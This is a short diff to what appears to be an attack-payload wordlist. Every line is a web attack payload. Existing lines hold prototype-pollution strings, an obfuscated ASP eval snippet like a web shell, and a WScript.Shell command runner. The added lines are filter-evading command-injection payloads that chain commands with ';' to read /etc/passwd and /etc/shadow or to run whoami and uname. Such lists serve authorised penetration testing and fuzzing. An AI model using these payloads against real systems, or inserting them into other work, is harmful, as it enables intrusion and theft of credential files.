@@ -81,3 +81,9 @@ __proto__[isAdmin]=true
 constructor[prototype][polluted]=1
 Ev al ("Ex"&"e"&"cute(""Server.ScriptTimeout=3600:On Error Resume Next:Function bd(byVal s):End Function"")")
 CreateObject("WScript.Shell").Run("calc")
+127.0.0.1;/b?n/c?t /e?c/p?sswd
+;/???/??t /etc/passwd
+;u$@name -a
+;who$1ami
+;w*ami
+;ca${}t /etc/shadow
